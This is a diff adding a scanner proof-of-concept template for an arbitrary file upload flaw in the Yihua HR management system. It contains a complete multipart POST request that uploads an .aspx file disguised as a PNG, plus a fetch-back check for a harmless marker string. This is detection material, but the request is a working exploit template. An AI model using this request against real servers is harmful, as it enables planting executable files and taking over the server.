@@ -1,0 +1,76 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3195
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /FileManage/upfile.aspx
+    Headers: 'Content-Type: multipart/form-data; boundary=TssBoundary7361'
+    PostData: "--TssBoundary7361\r\nContent-Disposition: form-data; name=\"__VIEWSTATE\"\r\n\r\n/wEPDwUKMTEwMjM4NDkyMWRktbRwLggX8FeyROMxp865VQxNInwjdx6WjO4Wq+j8FUg=\r\n--TssBoundary7361\r\nContent-Disposition: form-data; name=\"__VIEWSTATEGENERATOR\"\r\n\r\nBD080F3A\r\n--TssBoundary7361\r\nContent-Disposition: form-data; name=\"File\"; filename=\"tssvrfy1.aspx\"\r\nContent-Type: image/png\r\n\r\ntsstest123\r\n--TssBoundary7361\r\nContent-Disposition: form-data; name=\"UploadButton\"\r\n\r\n开始上传\r\n--TssBoundary7361--\r\n"
+    AdditionalParams: ""
+    Remark: 第1步：知识补全探测请求
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /FilesUpload/tssvrfy1.aspx
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第2步：知识补全探测请求
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: tsstest123
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - aspx
+Tags:
+  - file-upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 亿华人力资源管理系统upfile存在任意文件上传漏洞
+    Description: |-
+      亿华人力资源管理系统是一款全面的人力资源管理软件，旨在帮助企业实现员工档案管理规范化、薪资管理自动化、招聘管理流程化等目标。该系统涵盖了人力资源管理的各个方面，包括员工档案管理、薪资管理、招聘管理、培训管理、福利管理等。亿华人力资源管理系统upfile存在任意文件上传漏洞，攻击者可通过该漏洞获取服务器权限。
+      按预期响应特征判定：响应包含特征串「tsstest123」即判定。 依据：原文请求与回读路径：File 上传 1.aspx 后位于 /FilesUpload/1.aspx（保留原始文件名）；回读证据为正文回显标记 tsstest123。__VIEWSTATE 取自原文静态值，目标启用 ViewStateMAC 校验时会漏报（不影响判定准确性），故置信度降低。
+      响应特征随版本/部署变化时漏报；命中后建议人工复核确认。
+    Solution: 对上传文件做扩展名与内容白名单校验；存储目录与执行权限隔离；升级官方修复版本。
+    AffectedProducts: web.body="亿华人力资源管理系统" - 特征
+  en:
+    Name: upfile Arbitrary File Upload (Fetch-back Verify)
+    Description: |-
+      Judged by expected response signature: "tsstest123".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Whitelist-validate uploaded file extensions and content; isolate storage from execution; upgrade to the official fixed version.
+    AffectedProducts: upfile
+PocType: yaml
+AddTime: 2026-11-01T00:00:00+08:00
+References: https://www.yuque.com/xiaokp7/ocvun2/xnk6usd7it2uhng6
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
